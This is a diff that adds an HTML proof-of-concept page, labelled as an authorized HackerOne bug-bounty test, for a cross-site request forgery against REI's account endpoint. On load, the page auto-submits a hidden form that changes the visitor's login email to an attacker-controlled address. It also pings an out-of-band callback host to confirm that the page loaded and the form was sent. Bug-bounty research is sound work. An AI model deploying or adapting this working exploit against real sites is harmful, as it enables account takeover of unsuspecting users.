@@ -1,0 +1,20 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>kirasec rei_bbp CSRF PoC</title></head>
+<body>
+<h3>kirasec / HackerOne rei_bbp &mdash; authorized CSRF proof-of-concept</h3>
+<p>This page performs a single cross-site HTML form POST to
+<code>https://www.rei.com/rest/user/~/logon-id</code>. No script reads any REI response.</p>
+<iframe name="sink" style="width:420px;height:120px"></iframe>
+<form id="f" method="POST" target="sink"
+      action="https://www.rei.com/rest/user/~/logon-id"
+      enctype="application/x-www-form-urlencoded">
+  <input type="hidden" name="logonId" value="kirasec+reiattacker@wearehackerone.com">
+</form>
+<script>
+var OOB = "https://6ssd4gp3hp7mhudc62qzd5jpq8i9hy2qp.oob.jfpas.com";
+function beacon(p){ try{ new Image().src = OOB + "/CSRF-LOGONID/" + p + "?t=" + Date.now(); }catch(e){} }
+beacon("page-loaded");
+document.getElementById('f').submit();
+beacon("form-submitted");
+</script>
+</body></html>
